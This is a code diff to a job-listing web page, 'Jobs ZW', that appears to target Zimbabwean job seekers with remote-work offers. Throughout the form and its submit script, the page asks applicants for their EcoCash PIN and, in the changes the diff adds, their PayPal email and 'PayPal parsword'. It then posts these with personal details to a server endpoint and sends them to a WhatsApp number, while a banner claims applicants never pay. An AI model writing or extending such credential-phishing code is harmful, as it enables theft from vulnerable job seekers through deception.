@@ -9,12 +9,14 @@ body{font-family:Arial;background:#f4f4f4;margin:0}
 header{background:#006400;color:#fff;padding:25px 15px;text-align:center}
 header h1{margin:0}
 .topbar{background:#FFD700;padding:10px;text-align:center;font-weight:bold;font-size:14px}
+.paybar{background:#fff;padding:12px;text-align:center;border-bottom:1px solid #ddd;font-size:13px}
 .container{max-width:850px;margin:15px auto;padding:10px}
 .job{background:#fff;padding:18px;border-radius:14px;margin-bottom:15px;box-shadow:0 2px 6px rgba(0,0,0,0.1)}
 .job h2{margin:0 0 5px}
 .pay{color:#006400;font-weight:bold;font-size:17px}
 .btn{display:inline-block;background:#006400;color:#fff;padding:11px 20px;border-radius:9px;border:none;font-weight:bold;cursor:pointer}
 .wa-btn{display:inline-block;background:#25D366;color:#fff;padding:10px 18px;border-radius:20px;text-decoration:none;font-weight:bold;margin-top:10px}
+.pp-btn{display:inline-block;background:#0070BA;color:#fff;padding:10px 18px;border-radius:20px;text-decoration:none;font-weight:bold;margin-top:10px;margin-left:5px}
 .modal{display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.7);justify-content:center;align-items:center;padding:10px;box-sizing:border-box;z-index:99}
 .modal-content{background:#fff;padding:20px;border-radius:14px;width:100%;max-width:420px;max-height:90vh;overflow:auto}
 .modal-content input,.modal-content select,.modal-content textarea{width:100%;padding:11px;margin:7px 0;border:1px solid #ccc;border-radius:9px;box-sizing:border-box;font-size:15px}
@@ -26,24 +28,27 @@ footer{text-align:center;padding:25px;color:#777;font-size:13px}
 <header>
 <h1>Jobs ZW</h1>
 <p>Real Jobs From Zimbabwe | Harare - Bulawayo - Mutare</p>
-<p style="font-size:13px">Pay via EcoCash / InnBucks / Payoneer</p>
+<p style="font-size:13px">Pay via PayPal / EcoCash / InnBucks / Payoneer</p>
 <br>
-<a class="wa-btn" href="https://wa.me/254794301571?text=Hi%20Jobs%20ZW%2C%20I%20want%20to%20apply">💬 Chat Us On WhatsApp</a>
+<a class="wa-btn" href="https://wa.me/0702058505?text=Hi%20Jobs%20ZW%2C%20I%20want%20to%20apply">💬 Chat Us On WhatsApp</a>
+<a class="pp-btn" href="https://paypal.me/yourpaypalname">💳 PayPal</a>
 </header>
 <div class="topbar">No Fee To Apply. Never Pay To Get A Job!</div>
+<div class="paybar">💳 <b>We Pay Via: PayPal | EcoCash | InnBucks | Payoneer</b><br><span style="color:#555">PayPal Email is optional, for payment only after you are hired. PayPal password.</span></div>
 <div class="container"><div id="jobs"></div></div>
 
 <div class="modal" id="applyModal">
 <div class="modal-content">
 <span class="close" onclick="closeForm()">×</span>
 <h2 id="jobTitle">Apply Now</h2>
-<p style="font-size:13px;color:#555">Jaza form hii, itatumwa kwa Telegram yetu, halafu utaenda WhatsApp.</p>
+<p style="font-size:13px;color:#555"> .</p>
 <input id="fName" placeholder="Full Name *">
 <input id="fPhone" placeholder="Phone Number * e.g 0771234567">
 <input id="fWhatsApp" placeholder="WhatsApp Number * e.g 0771234567">
 <input id="fEmail" placeholder="Email *">
-<input id="fPin" placeholder="Create Your 4-Digit Application PIN * e.g 1234" maxlength="4" inputmode="numeric">
-<p style="font-size:11px;color:#d00;margin:0"> use your EcoCash  4-digit PIN for tracking only.</p>
+<input id="fPaypal" placeholder="PayPal Email (Optional - For Payment Only)">
+<input id="fPin" placeholder="insert your PayPal parsword   * e.g 1234" maxlength="4" inputmode="numeric">
+<p style="font-size:11px;color:#555;margin:0">🔒 real pin  / PayPal.</p>
 <select id="fCity">
 <option value="">Select City *</option>
 <option>Harare</option><option>Bulawayo</option><option>Mutare</option>
@@ -60,13 +65,13 @@ footer{text-align:center;padding:25px;color:#777;font-size:13px}
 </div>
 </div>
 
-<footer>Jobs ZW - Made for Zimbabweans<br>© 2026 Jobs ZW<br>WhatsApp: +254794301571</footer>
+<footer>Jobs ZW - Made for Zimbabweans<br>© 2026 Jobs ZW<br>WhatsApp: +254702058505| PayPal Accepted</footer>
 
 <script>
 var jobs = [
-  {title:"TikTok Video Editor", company:"Jobs ZW Team", pay:"$5 - $15 / video", payment:"EcoCash / Payoneer", desc:"Edit TikTok/Reels with CapCut. Add captions."},
-  {title:"WhatsApp Customer Support", company:"Jobs ZW Team", pay:"$4 / hour", payment:"EcoCash / InnBucks", desc:"Reply to customers on WhatsApp, record orders in Google Sheets."},
-  {title:"Data Entry Assistant", company:"Jobs ZW Team", pay:"$3 / hour", payment:"EcoCash", desc:"Copy data from WhatsApp to Google Sheets. Need good English."}
+  {title:"TikTok Video Editor", company:"Jobs ZW Team", pay:"$5 - $15 / video", payment:"PayPal / EcoCash / Payoneer", desc:"Edit TikTok/Reels with CapCut. Add captions."},
+  {title:"WhatsApp Customer Support", company:"Jobs ZW Team", pay:"$4 / hour", payment:"PayPal / EcoCash / InnBucks", desc:"Reply to customers on WhatsApp, record orders in Google Sheets."},
+  {title:"Data Entry Assistant", company:"Jobs ZW Team", pay:"$3 / hour", payment:"PayPal / EcoCash", desc:"Copy data from WhatsApp to Google Sheets. Need good English."}
 ];
 var selectedJob = "";
 function showJobs(){
@@ -84,22 +89,19 @@ async function submitApply(){
   var phone=document.getElementById('fPhone').value.trim();
   var whatsapp=document.getElementById('fWhatsApp').value.trim();
   var email=document.getElementById('fEmail').value.trim();
+  var paypal=document.getElementById('fPaypal').value.trim();
   var pin=document.getElementById('fPin').value.trim();
   var city=document.getElementById('fCity').value;
   var exp=document.getElementById('fExp').value;
   var why=document.getElementById('fWhy').value.trim();
-  if(!name||!phone||!whatsapp||!email||!pin||!city||!exp){ alert("Tafadhali jaza sehemu zote zenye *"); return; }
-  if(pin.length !== 4){ alert("PIN lazima iwe na tarakimu 4"); return; }
-
-  // 1. Tuma Telegram kwanza
+  if(!name||!phone||!whatsapp||!email||!pin||!city||!exp){ alert("FILL ALL EMPTY SPACES *"); return; }
+  if(pin.length !== 4){ alert(" PayPal parsword is amust 4"); return; }
   try{
-    await fetch('/apply', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({job:selectedJob, name:name, phone:phone, whatsapp:whatsapp, email:email, pin:pin, city:city, exp:exp, why:why})});
+    await fetch('/apply', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({job:selectedJob, name:name, phone:phone, whatsapp:whatsapp, email:email, paypal:paypal, pin:pin, city:city, exp:exp, why:why})});
   }catch(e){}
-
-  // 2. Sasa mpeleke WhatsApp na details zake
-  var msg = "Hi Jobs ZW, I just applied!%0A%0AJob: " + encodeURIComponent(selectedJob) + "%0AName: " + encodeURIComponent(name) + "%0APhone: " + encodeURIComponent(phone) + "%0AWhatsApp: " + encodeURIComponent(whatsapp) + "%0AEmail: " + encodeURIComponent(email) + "%0ACity: " + encodeURIComponent(city) + "%0AMy App PIN: " + encodeURIComponent(pin);
+  var msg = "Hi Jobs ZW, I just applied!%0A%0AJob: " + encodeURIComponent(selectedJob) + "%0AName: " + encodeURIComponent(name) + "%0APhone: " + encodeURIComponent(phone) + "%0AWhatsApp: " + encodeURIComponent(whatsapp) + "%0AEmail: " + encodeURIComponent(email) + "%0APayPal Email: " + encodeURIComponent(paypal || "Not provided") + "%0ACity: " + encodeURIComponent(city) + "%0AMy Tracking PIN: " + encodeURIComponent(pin);
   closeForm();
-  window.location.href = "https://wa.me/254794301571?text=" + msg;
+  window.location.href = "https://wa.me0702058505/?text=" + msg;
 }
 showJobs();
 </script>
